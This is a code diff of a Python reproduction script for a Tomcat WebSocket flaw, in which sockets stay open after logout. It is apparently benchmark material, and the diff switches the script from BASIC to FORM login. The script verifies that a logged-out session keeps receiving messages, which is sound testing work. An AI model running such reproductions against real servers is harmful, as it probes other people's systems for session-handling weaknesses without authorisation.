@@ -1,23 +1,19 @@
 #!/usr/bin/env python3
 """Manual reproduction of Apache Tomcat CVE-2026-73180 (WebSocket not closed on session end).
 
-Container-managed BASIC auth, so the WebSocket handshake is authenticated and Tomcat tracks the
-socket as an authenticated session (the only path on which it closes the socket when the HTTP
-session ends). Lifecycle:
-  subject + control authenticate -> each opens a WS (BASIC header + JSESSIONID cookie, so the
-  socket is bound to that authenticated HTTP session) -> pre-probe -> the SUBJECT changes its
-  session id (post-handshake) and logs out (session invalidated) -> admin publishes a probe
-  train -> we watch whether the subject's logged-out socket still receives.
+FORM (session-based) container auth: log in via j_security_check, then the WebSocket handshake
+is authenticated FROM the session (cookie only) and bound to that same session - so the socket
+is an authenticated session Tomcat tracks for close. Lifecycle:
+  subject + control log in -> each opens a WS (cookie only) -> pre-probe -> the SUBJECT changes
+  its session id (post-handshake) and logs out (session invalidated) -> admin publishes a probe
+  train -> watch whether the subject's logged-out socket still receives.
 
-Vulnerable 9.0.120: socket stays open and keeps receiving. Fixed 9.0.121: the container closes
-it on session end. Credentials come from REVOBENCH_PW_<USER>; never printed.
-
-    python repro.py --label tomcat:9.0.120
+Vulnerable 9.0.120: socket stays open and keeps receiving. Fixed 9.0.121: closed on session end.
+Credentials come from REVOBENCH_PW_<USER>; never printed.
 """
 
 import argparse
 import asyncio
-import base64
 import os
 import time
 
@@ -44,32 +40,29 @@ def password_for(user: str) -> str:
     return v
 
 
-def basic_header(user: str) -> str:
-    raw = f"{user}:{password_for(user)}".encode()
-    return "Basic " + base64.b64encode(raw).decode()
-
-
 class Socket:
     def __init__(self, name: str) -> None:
         self.name = name
         self.ws = None
         self.seen: dict[str, int] = {}
+        self.diag: str | None = None
         self.closed = False
         self.closed_t_ns: int | None = None
         self._task: asyncio.Task | None = None
 
-    async def open(self, user: str, jsessionid: str) -> None:
-        self.ws = await connect(
-            WS, open_timeout=10,
-            additional_headers=[("Authorization", basic_header(user)),
-                                ("Cookie", f"JSESSIONID={jsessionid}")],
-        )
+    async def open(self, jsessionid: str) -> None:
+        self.ws = await connect(WS, open_timeout=10,
+                                additional_headers=[("Cookie", f"JSESSIONID={jsessionid}")])
         self._task = asyncio.create_task(self._read())
 
     async def _read(self) -> None:
         try:
             async for raw in self.ws:
-                self.seen[raw if isinstance(raw, str) else raw.decode()] = now()
+                text = raw if isinstance(raw, str) else raw.decode()
+                if text.startswith("DIAG "):
+                    self.diag = text
+                else:
+                    self.seen[text] = now()
         except ConnectionClosed:
             pass
         except Exception:
@@ -97,11 +90,15 @@ async def wait_seen(sock: Socket, body: str, timeout_s: float) -> bool:
     return False
 
 
-async def authed_session(user: str) -> tuple[httpx.AsyncClient, str]:
-    """Authenticate `user` via BASIC; return the client (carrying creds+cookie) and JSESSIONID."""
-    client = httpx.AsyncClient(base_url=BASE, timeout=10, trust_env=False, auth=(user, password_for(user)))
-    r = await client.get("/whoami")
-    r.raise_for_status()  # 200 means authenticated and a session cookie was set
+async def form_login(user: str) -> tuple[httpx.AsyncClient, str]:
+    """FORM login via j_security_check; returns the client (carrying the authed session) + JSESSIONID."""
+    client = httpx.AsyncClient(base_url=BASE, timeout=10, trust_env=False, follow_redirects=True)
+    await client.get("/whoami")  # establishes a session (redirects to login.html)
+    await client.post("/j_security_check",
+                      data={"j_username": user, "j_password": password_for(user)})
+    me = await client.get("/whoami")
+    if me.status_code != 200:
+        raise SystemExit(f"{user} FORM login failed: {me.status_code}")
     return client, client.cookies["JSESSIONID"]
 
 
@@ -115,11 +112,13 @@ async def main() -> int:
     ws_subj = Socket("subject")
     ws_ctrl = Socket("control")
     try:
-        subj, subj_sid = await authed_session("rahul")
-        ctrl, ctrl_sid = await authed_session("anita")
-        await ws_subj.open("rahul", subj_sid)
-        await ws_ctrl.open("anita", ctrl_sid)
+        subj, subj_sid = await form_login("rahul")
+        ctrl, ctrl_sid = await form_login("anita")
+        await ws_subj.open(subj_sid)
+        await ws_ctrl.open(ctrl_sid)
         await asyncio.sleep(0.5)
+        print(f"subject WS {ws_subj.diag}")  # confirms principal + bound session id
+        print(f"subject login session JSESSIONID={subj_sid}")
 
         (await admin.post("/publish", params={"body": "pre:warmup"})).raise_for_status()
         pre_s = await wait_seen(ws_subj, "pre:warmup", 3)
@@ -136,10 +135,10 @@ async def main() -> int:
         print(f"change-session -> {chg.status_code}")
         await subj.post("/logout")
         t_ack = now()
-        # HTTP read AFTER logout, sent WITHOUT credentials -> the constraint returns 401.
-        async with httpx.AsyncClient(base_url=BASE, timeout=10, trust_env=False) as anon:
-            after = (await anon.get("/whoami")).status_code
-        print(f"subject /whoami after logout (no creds) = {after} (expect 401)")
+        # FORM serves the login PAGE (200) for denied requests, so check the body, not the code.
+        r = await subj.get("/whoami")
+        denied = ("j_security_check" in r.text) or r.status_code in (401, 403)
+        print(f"subject /whoami after logout: status={r.status_code} denied={denied} (expect denied)")
 
         rows = []
         for k in range(PROBES):
